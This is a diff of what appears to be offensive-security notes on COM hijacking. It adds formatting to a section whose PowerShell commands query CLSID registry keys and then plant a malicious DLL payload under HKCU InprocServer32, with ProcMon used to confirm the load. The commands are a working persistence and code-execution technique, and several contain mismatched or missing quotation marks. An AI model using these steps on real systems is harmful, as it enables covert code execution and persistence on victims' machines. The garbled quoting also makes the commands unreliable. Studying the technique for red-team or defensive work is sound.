@@ -37,13 +37,14 @@ Get-Item -Path "HKLM:\<path to CLSID>
 Get-Item -Path "HKCU:\<path to CLSID>
 ```
 
+
 - Plant malicious dll in each missing key
 
 ```
 New-Item -Path "HKCU:Software\Classes\CLSID" -NAME "{CLSID"}"
 New-Item -Path "HKCU:Software\Classes\CLSID\<CLSID> -Name "InprocServer32" -Value <payload>
 New-ItemProperty -Path "HKCU:Software\Classes\CLSID\<CLSID>\InprocServer32" -Name "ThreadingModel" -Value "Both"
-
+```
 
 - Use ProcMon to monitor the load image event to see if malicious DLL is being loaded
 
